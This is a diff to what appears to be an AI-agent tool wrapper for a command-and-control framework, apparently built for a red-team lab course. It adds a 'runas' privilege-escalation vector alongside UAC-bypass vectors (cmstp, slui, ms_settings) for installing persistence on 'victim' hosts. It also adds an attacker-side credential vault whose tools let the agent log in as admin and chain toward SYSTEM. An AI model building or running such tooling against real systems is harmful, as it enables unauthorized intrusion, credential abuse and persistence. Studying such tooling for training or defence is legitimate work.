@@ -619,7 +619,7 @@ def t_token_spawn_as(pid: int, cmd: str):
 # ── Raw (allowlisted) ────────────────────────────────────────────────
 
 RAW_ALLOWED = {"ssh", "rdp", "registry", "activity", "notify", "shell",
-               "pivot", "recon", "boot", "token"}
+               "pivot", "recon", "boot", "token", "cred"}
 
 
 @tool("raw", "Send any module/action payload verbatim (allowlisted modules only).",
@@ -693,17 +693,51 @@ def t_victim_checkins():
       "the victim's collector exe must install. The decision MUST reach the "
       "server inside the check-in window (default 20 s) — if nobody answers, "
       "the attacker-host matrix auto-decides (standard-user victims auto-get "
-      "'standard'). vector: cmstp|slui|ms_settings|direct|standard|none "
-      "(standard = install at user rights, NO elevation attempted — the right "
-      "answer for a non-admin victim; none = abort install silently). Lead "
+      "'standard', or 'runas' when a credential is registered). vector: "
+      "cmstp|slui|ms_settings|direct|standard|runas|none "
+      "(standard = user-rights foothold, no elevation; runas = T1078 "
+      "secondary logon with a registered credential — the victim stays "
+      "standard, the AGENT wakes as admin and auto-chains toward SYSTEM; "
+      "none = abort install silently). Lead "
       "with choose_uac_vector's verdict unless the human overrides it. "
       "Installs persistence on the victim machine — destructive.",
       {"victim_id": "int (from the victim_checkin event)",
-       "vector": "cmstp | slui | ms_settings | direct | standard | none | auto"},
+       "vector": "cmstp | slui | ms_settings | direct | standard | runas | none | auto",
+       "cred": "string, OPTIONAL credential label when vector=runas "
+               "(see creds_list); omit to use the sole registered one"},
       destructive=True)
-def t_victim_decision(victim_id: int, vector: str):
-    return _send("boot", {"action": "decide", "victim_id": victim_id,
-                          "vector": vector})
+def t_victim_decision(victim_id: int, vector: str, cred: str = ""):
+    p = {"action": "decide", "victim_id": victim_id, "vector": vector}
+    if cred:
+        p["cred"] = cred
+    return _send("boot", p)
+
+
+# ── CRED vault (attacker-host, memory-only) — unlocks vector=runas ────
+
+@tool("creds_add", "Register an admin credential on the ATTACKER host (never "
+      "sent anywhere except inside a runas decision frame; never on disk; "
+      "passwords never echoed back). This is what lets a STANDARD victim "
+      "elevate: T1078 valid accounts. Lab passwords only — the C2 channel "
+      "is cleartext by course design.",
+      {"label": "string, handle e.g. 'red-lab'", "user": "string",
+       "password": "***", "domain": "string, optional (host or domain)"})
+def t_creds_add(label: str, user: str, password: str, domain: str = ""):
+    return _send("cred", {"action": "add", "label": label, "user": user,
+                          "password": password, "domain": domain})
+
+
+@tool("creds_list", "Registered credentials with secrets REDACTED (label, "
+      "user, domain, sha-8 fingerprint).", {})
+def t_creds_list():
+    return _send("cred", {"action": "list"})
+
+
+@tool("creds_delete", "Wipe a registered credential from the attacker-host "
+      "vault (after the lab window ends — they live in memory only and die "
+      "with the server anyway).", {"label": "string"})
+def t_creds_delete(label: str):
+    return _send("cred", {"action": "delete", "label": label})
 
 
 def _local_standalone() -> str:
